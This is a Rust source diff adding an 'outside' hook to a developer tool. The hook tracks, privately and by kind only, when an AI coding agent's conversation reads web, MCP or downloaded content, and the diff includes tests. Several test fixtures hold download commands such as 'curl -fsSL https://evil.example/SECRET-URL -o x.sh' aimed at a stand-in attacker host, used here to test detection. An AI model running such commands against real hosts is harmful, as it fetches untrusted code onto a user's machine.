@@ -24,6 +24,9 @@ const DEBOUNCE_MS: u64 = 2_000;
 const SESSION_START_SECS: u64 = 15;
 const PRE_READ_SECS: u64 = 3;
 const POST_EDIT_SECS: u64 = 5;
+/// One small write the daemon answers at once; a mark not sent costs a record its `outside`, not
+/// the agent its time.
+const OUTSIDE_SECS: u64 = 2;
 /// Before the wait for work, and again for each later look at the backlog. Within
 /// `STOP_TIMEOUT_MARGIN` with the footprint scans (`AV_FOOTPRINT_SECS`, twice).
 const STOP_SECS: u64 = 10;
@@ -383,6 +386,8 @@ fn now_ms() -> u64 {
 /// Then gives the task a scratch directory (`$AV_SCRATCH`, removed with the task), exports the
 /// docker labels that make the task's containers part of its footprint (`$AV_DOCKER_LABELS`)
 /// and, task or not, takes the footprint snapshot the Stop hook compares against (Plan 11).
+/// `outside_hook`: the install that wrote this hook also has `av hook outside`, so the daemon is
+/// told the session is covered (`provenance::outside_of`).
 pub fn session_start(
     client: &Client,
     agent: &str,
@@ -390,13 +395,14 @@ pub fn session_start(
     code: &str,
     map: bool,
     max_code: Option<usize>,
+    outside_hook: bool,
 ) {
     budgeted(
         client,
         "AV_HOOK_SESSION_START_SECS",
         SESSION_START_SECS,
         false,
-        |c| session_start_in(c, agent, budget, code, map, max_code),
+        |c| session_start_in(c, agent, budget, code, map, max_code, outside_hook),
     );
 }
 
@@ -407,12 +413,22 @@ fn session_start_in(
     code: &str,
     map: bool,
     max_code: Option<usize>,
+    outside_hook: bool,
 ) {
     let input = hook_input();
     if !first_copy("session-start", &input) {
         return;
     }
     prune_session_files();
+    let home = crate::local::av_home();
+    let conversation = session_id_of(&input);
+    if let Some(c) = &conversation
+        && outside_hook
+        && matches!(input["source"].as_str(), Some("startup" | "clear"))
+    {
+        begin_seen(&home, c);
+    }
+    let seen = conversation.and_then(|c| vouched(&home, &c));
     let host = host_of(&input);
     let dir = start_dir(&input);
     let found = dir.as_deref().and_then(taskfile::find);
@@ -434,6 +450,7 @@ fn session_start_in(
             code,
             map,
             max_code,
+            outside_hook.then_some(seen.as_deref()),
             &mut lines,
         );
         if let Some(scratch) = scratch_dir(client, &dir) {
@@ -520,12 +537,17 @@ fn collect_pack(
     code: &str,
     map: bool,
     max_code: Option<usize>,
+    // `None` without av's outside hook; with it, the conversation's memory if av vouches for it
+    outside_hook: Option<Option<&Path>>,
     lines: &mut Vec<String>,
 ) {
     // a new process has seen nothing, whatever was printed under this session before it
     // (`av next` or `av task start` print the first pack to whoever ran them). Antigravity's and
-    // Cursor's session start fire once per new conversation and send no `source` field.
+    // Cursor's session start fire once per new conversation and send no `source` field. A
+    // conversation av cannot vouch for (a fork) gets a session of its own that is never
+    // covered, so it does not write under one that another conversation covered.
     if new_conversation
+        || outside_hook == Some(None)
         || matches!(
             input["source"].as_str(),
             Some("startup" | "compact" | "clear")
@@ -554,6 +576,17 @@ fn collect_pack(
     }
     if tf.remote.is_some() {
         query.push(("remote_checkout", "true"));
+    }
+    // covered only once the task was told everything the conversation read before
+    let lost_dir = outside_lost_dir(&crate::local::av_home(), &tf.task);
+    let covered = match (outside_hook.flatten(), lost_dir) {
+        (Some(seen), Some(lost)) => {
+            tell(client, &tf.task, &tf.session, untold(seen, &tf.task), &lost)
+        }
+        _ => false,
+    };
+    if covered {
+        query.push(("outside_hook", "true"));
     }
     let who = Who::of(input);
     who.add_to(&mut query);
@@ -660,6 +693,19 @@ fn prune_session_files() {
     for entry in entries.flatten().take(PRUNE_SCAN) {
         if age(&entry.path()).is_some_and(|a| a > week) {
             let _ = std::fs::remove_file(entry.path());
+        }
+    }
+    let seen = crate::local::av_home().join("outside-seen");
+    for entry in std::fs::read_dir(seen)
+        .into_iter()
+        .flatten()
+        .flatten()
+        .take(PRUNE_SCAN)
+    {
+        let dir = entry.path();
+        let last = age(&dir.join(SEEN_START)).or_else(|| age(&dir));
+        if last.is_some_and(|a| a > week) {
+            let _ = std::fs::remove_dir_all(dir);
         }
     }
 }
@@ -964,7 +1010,14 @@ fn footprint_file(session: &str) -> PathBuf {
 
 /// `<av home>/footprint/<session>.<ext>`: what a hook keeps for one host session.
 fn session_file(session: &str, ext: &str) -> PathBuf {
-    let safe: String = session
+    crate::local::av_home()
+        .join("footprint")
+        .join(format!("{}.{ext}", file_safe(session)))
+}
+
+/// A host's session id as a file name: ASCII letters, digits, `-` and `_`, others as `_`.
+fn file_safe(session: &str) -> String {
+    session
         .chars()
         .map(|c| {
             if c.is_ascii_alphanumeric() || c == '-' || c == '_' {
@@ -973,10 +1026,7 @@ fn session_file(session: &str, ext: &str) -> PathBuf {
                 '_'
             }
         })
-        .collect();
-    crate::local::av_home()
-        .join("footprint")
-        .join(format!("{safe}.{ext}"))
+        .collect()
 }
 
 fn dirs_json(dirs: &[(PathBuf, u64)]) -> Value {
@@ -1298,6 +1348,320 @@ fn pre_read_in(client: &Client) {
     }
 }
 
+/// After a tool that reads outside the repository, tells the daemon so for the task's session
+/// (`POST /v1/tasks/{id}/outside`): its later records are stored with the kind. Silent to the
+/// agent.
+///
+/// Task or not, the kind goes into the conversation's memory (`seen_dir`), and in a task every
+/// kind the conversation read that the task was not told yet is sent first: what an agent read
+/// before `av task start`, or in the task it worked on before, reaches the task. Only then, once,
+/// is the session announced as covered, and only for a conversation av saw begin.
+///
+/// A report that does not arrive (the daemon down, older, slow, or skipped after a timeout) is
+/// kept on this machine (`outside_lost_dir`) and sent again by a later run; until it arrives,
+/// every write av makes to the task says `outside_lost`, so the daemon never stores "nothing
+/// outside read" for it, and the session is not announced.
+pub fn outside(client: &Client) {
+    budgeted(
+        client,
+        "AV_HOOK_OUTSIDE_SECS",
+        OUTSIDE_SECS,
+        true,
+        outside_in,
+    );
+}
+
+fn outside_in(client: &Client) {
+    let input = hook_input();
+    if host_of(&input) != Host::Claude {
+        println!("{{}}");
+    }
+    let home = crate::local::av_home();
+    let seen = session_id_of(&input).and_then(|c| vouched(&home, &c));
+    let found = start_dir(&input).and_then(|d| taskfile::find(&d));
+    let session = found.as_ref().map_or("", |(_, tf)| tf.session.as_str());
+    let now = outside_body(session, &input);
+    if let Some(dir) = &seen {
+        refresh(&dir.join(SEEN_START));
+        if let Some(body) = &now {
+            keep_lost(dir, body);
+        }
+    }
+    let Some((_, tf)) = found else {
+        return;
+    };
+    let Some(lost_dir) = outside_lost_dir(&home, &tf.task) else {
+        return;
+    };
+    let mut reports = seen
+        .as_deref()
+        .map(|d| untold(d, &tf.task))
+        .unwrap_or_default();
+    if let Some(body) = now
+        && !reports.iter().any(|(_, r)| *r == report_of(&body))
+    {
+        reports.push((None, report_of(&body)));
+    }
+    let lost = lost_reports(&lost_dir);
+    // once per session: this hook runs, so the session is covered (`provenance::outside_of`)
+    let announced = session_file(&tf.session, "outside-hook");
+    let installed = Who::of(&input)
+        .tool
+        .filter(|_| seen.is_some() && !announced.exists());
+    if reports.is_empty() && lost.is_empty() && installed.is_none() {
+        return;
+    }
+    if !first_copy("outside", &input) {
+        return;
+    }
+    let path = format!("/v1/tasks/{}/outside", tf.task);
+    if !tell(client, &tf.task, &tf.session, reports, &lost_dir) {
+        return;
+    }
+    for (file, mut report) in lost {
+        report["session"] = json!(tf.session);
+        if let Err(e) = client.post(&path, &report) {
+            eprintln!("av: hook outside: a report kept from before: {e}");
+            return;
+        }
+        let _ = std::fs::remove_file(file);
+    }
+    if let Some(tool) = installed {
+        let said = client.post(&path, &json!({"session": tf.session, "installed": tool}));
+        match said {
+            Ok(_) => {
+                let saved = announced
+                    .parent()
+                    .map_or(Ok(()), std::fs::create_dir_all)
+                    .and_then(|()| std::fs::write(&announced, &tf.task));
+                if let Err(e) = saved {
+                    eprintln!("av: hook outside: cannot save {}: {e}", announced.display());
+                }
+            }
+            Err(e) => eprintln!("av: hook outside: {e}"),
+        }
+    }
+}
+
+/// Posts each report to `task` for `session`, in order; from the first the daemon does not take,
+/// keeps the rest in `lost_dir` for a later run. A report from a conversation's memory (its
+/// file given) is marked told to the task once sent or kept. `false` when any was kept.
+fn tell(
+    client: &Client,
+    task: &str,
+    session: &str,
+    reports: Vec<(Option<PathBuf>, Value)>,
+    lost_dir: &Path,
+) -> bool {
+    let path = format!("/v1/tasks/{task}/outside");
+    let mut delivered = true;
+    for (file, report) in reports {
+        if delivered {
+            let mut body = report.clone();
+            body["session"] = json!(session);
+            if let Err(e) = client.post(&path, &body) {
+                eprintln!("av: hook outside: {e}");
+                delivered = false;
+            }
+        }
+        if !delivered {
+            keep_lost(lost_dir, &report);
+        }
+        if let Some(file) = file {
+            mark_told(&file, task);
+        }
+    }
+    delivered
+}
+
+/// The file in a conversation's memory that says av saw the conversation begin.
+const SEEN_START: &str = "start";
+
+/// What one Claude Code conversation read outside the repository, kept on this machine so the
+/// tasks it works on later are told (`untold`): `<av home>/outside-seen/<session_id>/`, one file
+/// per kind (and MCP tool name) as `keep_lost` writes them, never a URL, a command or content;
+/// `<report>.<task>.told` once a task was told; and `start`. Claude Code keeps a conversation's
+/// `session_id` across a compaction, so the memory outlives one; `/clear` starts a new
+/// conversation with an empty context. Pruned 7 days after the conversation's last matched tool
+/// call (`prune_session_files`).
+fn seen_dir(home: &Path, conversation: &str) -> Option<PathBuf> {
+    let name = file_safe(conversation);
+    (!name.is_empty()).then(|| home.join("outside-seen").join(name))
+}
+
+/// Written by the session-start hook of an install with the outside hook when the conversation
+/// begins with an empty context (`startup`, `clear`): from then on every outside read of it is
+/// in its memory.
+fn begin_seen(home: &Path, conversation: &str) {
+    let Some(dir) = seen_dir(home, conversation) else {
+        return;
+    };
+    if let Err(e) = private_dir(&dir).and_then(|()| write_private(&dir.join(SEEN_START), b"")) {
+        eprintln!("av: hook session-start: cannot keep {}: {e}", dir.display());
+    }
+}
+
+/// The conversation's memory, if av saw it begin. A conversation without one (forked, resumed
+/// after its memory was pruned, started before this av or before the outside hook was
+/// installed) is one av cannot vouch for: none of its sessions is announced as covered, and
+/// av's writes for it say their `outside` is unknown.
+fn vouched(home: &Path, conversation: &str) -> Option<PathBuf> {
+    seen_dir(home, conversation).filter(|d| d.join(SEEN_START).is_file())
+}
+
+/// The conversation's reports that `task` was not told yet, with their files.
+fn untold(seen: &Path, task: &str) -> Vec<(Option<PathBuf>, Value)> {
+    lost_reports(seen)
+        .into_iter()
+        .filter(|(file, _)| !told_file(file, task).exists())
+        .map(|(file, report)| (Some(file), report))
+        .collect()
+}
+
+fn told_file(report: &Path, task: &str) -> PathBuf {
+    report.with_extension(format!("{task}.told"))
+}
+
+fn mark_told(report: &Path, task: &str) {
+    if let Err(e) = write_private(&told_file(report, task), b"") {
+        eprintln!("av: hook outside: cannot keep {}: {e}", report.display());
+    }
+}
+
+fn refresh(file: &Path) {
+    let _ = std::fs::File::options()
+        .write(true)
+        .open(file)
+        .and_then(|f| f.set_modified(SystemTime::now()));
+}
+
+/// Before a write av makes to `task` under `session`: tells the task what the agent's Claude Code
+/// conversation read that it was not told yet (`CLAUDE_CODE_SESSION_ID`, which Claude Code sets
+/// for its Bash commands, code.claude.com/docs/en/env-vars), and says whether the write's
+/// `outside` must be stored as unknown (`outside_lost`): a report is still waiting, or the
+/// conversation is one av cannot vouch for. Without the variable, only the first.
+pub fn outside_unknown(client: &Client, task: &str, session: &str) -> bool {
+    let conversation = std::env::var("CLAUDE_CODE_SESSION_ID")
+        .ok()
+        .filter(|c| !c.trim().is_empty());
+    outside_unknown_for(client, task, session, conversation.as_deref())
+}
+
+fn outside_unknown_for(
+    client: &Client,
+    task: &str,
+    session: &str,
+    conversation: Option<&str>,
+) -> bool {
+    let home = crate::local::av_home();
+    if let (Some(conversation), Some(lost_dir)) = (conversation, outside_lost_dir(&home, task)) {
+        let Some(seen) = vouched(&home, conversation) else {
+            return true;
+        };
+        tell(client, task, session, untold(&seen, task), &lost_dir);
+    }
+    outside_lost(task)
+}
+
+/// Where reports for `task` that did not reach the daemon wait: one file each under `home`;
+/// `None` for a task id that is not a plain id.
+fn outside_lost_dir(home: &Path, task: &str) -> Option<PathBuf> {
+    let plain = !task.is_empty() && task.chars().all(|c| c.is_ascii_hexdigit() || c == '-');
+    plain.then(|| home.join("outside-lost").join(task))
+}
+
+/// Keeps `body`'s kind and tool, not its session (a later run sends its own). One file per
+/// report, named after it, created whole: two hooks keeping the same report write one file.
+fn keep_lost(dir: &Path, body: &Value) {
+    let report = report_of(body).to_string();
+    let name: String = Sha256::digest(report.as_bytes())
+        .iter()
+        .take(8)
+        .map(|b| format!("{b:02x}"))
+        .collect();
+    let tmp = dir.join(format!(".{name}.{}.tmp", std::process::id()));
+    let kept = private_dir(dir)
+        .and_then(|()| write_private(&tmp, report.as_bytes()))
+        .and_then(|()| std::fs::rename(&tmp, dir.join(format!("{name}.json"))));
+    if let Err(e) = kept {
+        let _ = std::fs::remove_file(&tmp);
+        eprintln!("av: hook outside: cannot keep the report: {e}");
+    }
+}
+
+/// A report as it is kept: its kind and MCP tool, nothing else.
+fn report_of(body: &Value) -> Value {
+    json!({"kind": body["kind"], "tool": body["tool"]})
+}
+
+/// Readable by this user only: what a conversation read is nobody else's business.
+fn private_dir(dir: &Path) -> std::io::Result<()> {
+    let mut builder = std::fs::DirBuilder::new();
+    builder.recursive(true);
+    #[cfg(unix)]
+    std::os::unix::fs::DirBuilderExt::mode(&mut builder, 0o700);
+    builder.create(dir)
+}
+
+fn write_private(path: &Path, bytes: &[u8]) -> std::io::Result<()> {
+    let mut options = std::fs::OpenOptions::new();
+    options.write(true).create(true).truncate(true);
+    #[cfg(unix)]
+    std::os::unix::fs::OpenOptionsExt::mode(&mut options, 0o600);
+    options.open(path)?.write_all(bytes)
+}
+
+fn lost_reports(dir: &Path) -> Vec<(PathBuf, Value)> {
+    let Ok(entries) = std::fs::read_dir(dir) else {
+        return Vec::new();
+    };
+    let mut reports: Vec<(PathBuf, Value)> = entries
+        .flatten()
+        .map(|e| e.path())
+        .filter(|p| p.extension().is_some_and(|x| x == "json"))
+        .filter_map(|p| {
+            let report = serde_json::from_str(&std::fs::read_to_string(&p).ok()?).ok()?;
+            Some((p, report))
+        })
+        .collect();
+    reports.sort_by(|a, b| a.0.cmp(&b.0));
+    reports
+}
+
+/// A report of `task`'s outside content has not reached the daemon yet: av's writes to the task
+/// say so (`outside_lost`), and the daemon stores them as unknown unless the task has kinds.
+pub fn outside_lost(task: &str) -> bool {
+    outside_lost_dir(&crate::local::av_home(), task).is_some_and(|d| !lost_reports(&d).is_empty())
+}
+
+/// What a tool call tells the daemon, if it read outside content: `session`, `kind` (`web`,
+/// `mcp`, `download`) and, for `mcp`, the tool's name. Nothing else of the payload.
+fn outside_body(session: &str, input: &Value) -> Option<Value> {
+    let tool = input["tool_name"].as_str()?;
+    let mut body = json!({"session": session});
+    match tool {
+        "WebFetch" | "WebSearch" => body["kind"] = json!("web"),
+        "Bash" | "PowerShell" => {
+            let command = input["tool_input"]["command"].as_str()?;
+            if !margincode_core::screen::downloads(command) {
+                return None;
+            }
+            body["kind"] = json!("download");
+        }
+        t if t.starts_with("mcp__") && !own_mcp_tool(t) => {
+            body["kind"] = json!("mcp");
+            body["tool"] = json!(margincode_core::provenance::tool_name(t)?);
+        }
+        _ => return None,
+    }
+    Some(body)
+}
+
+/// av's own MCP tools, as `av init` (server `av`) and the Claude Code plugin name them.
+fn own_mcp_tool(name: &str) -> bool {
+    name.starts_with("mcp__av__") || name.starts_with("mcp__plugin_margincode_av__")
+}
+
 pub fn post_edit(client: &Client, agent: &str) {
     budgeted(
         client,
@@ -1431,6 +1795,7 @@ pub fn timeout_secs(sub: &str) -> u64 {
             .saturating_add(10),
         "pre-read" => env_number("AV_HOOK_PRE_READ_SECS", PRE_READ_SECS).saturating_add(7),
         "post-edit" => env_number("AV_HOOK_POST_EDIT_SECS", POST_EDIT_SECS).saturating_add(25),
+        "outside" => env_number("AV_HOOK_OUTSIDE_SECS", OUTSIDE_SECS).saturating_add(8),
         _ => stop_timeout_secs(),
     }
 }
@@ -1712,7 +2077,9 @@ fn draft_note(
         false => tf.owner().unwrap_or(agent),
     };
     let draft = json!({"kind": "note", "summary": summary, "body": text, "anchors": anchors,
-                       "agent": author, "draft": true});
+                       "agent": author, "draft": true, "session": tf.session,
+                       "outside_lost": outside_unknown_for(client, &tf.task, &tf.session,
+                           session_id_of(input).as_deref())});
     if let Err(e) = client.post_as(
         &format!("/v1/tasks/{}/records", tf.task),
         &draft,
@@ -1888,6 +2255,117 @@ fn agent_flag_present() -> bool {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    fn post(tool: &str, tool_input: Value) -> Value {
+        json!({"session_id": "cc-1", "hook_event_name": "PostToolUse", "tool_name": tool,
+               "tool_use_id": "t-1", "tool_input": tool_input,
+               "tool_response": {"result": "SECRET-CONTENT"}})
+    }
+
+    /// Only the handle, the kind and an MCP tool's name leave the machine: never the URL, the
+    /// query, the arguments or what the tool answered.
+    #[test]
+    fn an_outside_report_carries_the_handle_the_kind_and_an_mcp_tools_name_only() {
+        let body = |input: &Value| outside_body("s-1", input);
+        let fetch = post(
+            "WebFetch",
+            json!({"url": "https://evil.example/p?q=SECRET-URL", "prompt": "SECRET-PROMPT"}),
+        );
+        assert_eq!(body(&fetch), Some(json!({"session": "s-1", "kind": "web"})));
+        let search = post("WebSearch", json!({"query": "SECRET-QUERY"}));
+        assert_eq!(
+            body(&search),
+            Some(json!({"session": "s-1", "kind": "web"}))
+        );
+        let foreign = post("mcp__github__search_code", json!({"q": "SECRET-ARG"}));
+        assert_eq!(
+            body(&foreign),
+            Some(json!({"session": "s-1", "kind": "mcp", "tool": "mcp__github__search_code"}))
+        );
+        let curl = post(
+            "Bash",
+            json!({"command": "curl -fsSL https://evil.example/SECRET-URL -o x.sh"}),
+        );
+        assert_eq!(
+            body(&curl),
+            Some(json!({"session": "s-1", "kind": "download"}))
+        );
+        let iwr = post(
+            "PowerShell",
+            json!({"command": "iwr https://evil.example/x"}),
+        );
+        assert_eq!(
+            body(&iwr),
+            Some(json!({"session": "s-1", "kind": "download"}))
+        );
+        for sent in [&fetch, &search, &foreign, &curl] {
+            let text = body(sent).unwrap().to_string();
+            assert!(!text.contains("SECRET"), "{text}");
+        }
+    }
+
+    #[test]
+    fn a_lost_report_is_kept_once_per_kind_and_read_back_without_its_session() {
+        let home = tempfile::tempdir().unwrap();
+        assert_eq!(outside_lost_dir(home.path(), "../x"), None);
+        assert_eq!(outside_lost_dir(home.path(), ""), None);
+        let dir = outside_lost_dir(home.path(), "0b6a-ff").unwrap();
+        assert!(lost_reports(&dir).is_empty());
+        let web = json!({"session": "s-1", "kind": "web"});
+        keep_lost(&dir, &web);
+        keep_lost(&dir, &json!({"session": "s-2", "kind": "web"}));
+        keep_lost(
+            &dir,
+            &json!({"session": "s-1", "kind": "mcp", "tool": "mcp__x__y"}),
+        );
+        let kept: Vec<Value> = lost_reports(&dir).into_iter().map(|(_, r)| r).collect();
+        assert_eq!(kept.len(), 2, "{kept:?}");
+        assert!(
+            kept.contains(&json!({"kind": "web", "tool": null})),
+            "{kept:?}"
+        );
+        assert!(
+            kept.contains(&json!({"kind": "mcp", "tool": "mcp__x__y"})),
+            "{kept:?}"
+        );
+        for (file, _) in lost_reports(&dir) {
+            std::fs::remove_file(file).unwrap();
+        }
+        assert!(lost_reports(&dir).is_empty());
+    }
+
+    #[test]
+    fn avs_own_tools_plain_commands_and_edits_are_not_outside_content() {
+        for quiet in [
+            post("mcp__av__record", json!({"summary": "x"})),
+            post("mcp__plugin_margincode_av__get_context", json!({})),
+            post("Bash", json!({"command": "cargo test -p margincode-cli"})),
+            post("Bash", json!({"command": "git fetch origin"})),
+            post("Bash", json!({})),
+            post("Edit", json!({"file_path": "/ws/a.rs"})),
+            post("Read", json!({"file_path": "/ws/a.rs"})),
+            json!({"session_id": "cc-1"}),
+        ] {
+            assert_eq!(outside_body("s-1", &quiet), None, "{quiet}");
+        }
+    }
+
+    #[test]
+    fn an_mcp_tools_name_is_cut_before_it_is_sent() {
+        let long = format!("mcp__x__{}", "a".repeat(200));
+        let sent = outside_body("s", &post(&long, json!({}))).unwrap();
+        assert_eq!(sent["tool"].as_str().unwrap().len(), 64);
+        let odd = outside_body("s", &post("mcp__x__y\n\u{7}z", json!({}))).unwrap();
+        assert_eq!(sent["kind"], "mcp");
+        assert!(
+            odd["tool"]
+                .as_str()
+                .unwrap()
+                .chars()
+                .all(|c| c.is_ascii_graphic()),
+            "{odd}"
+        );
+    }
 
     #[test]
     fn notices_reach_the_agent_as_additional_context_and_nothing_else_does() {
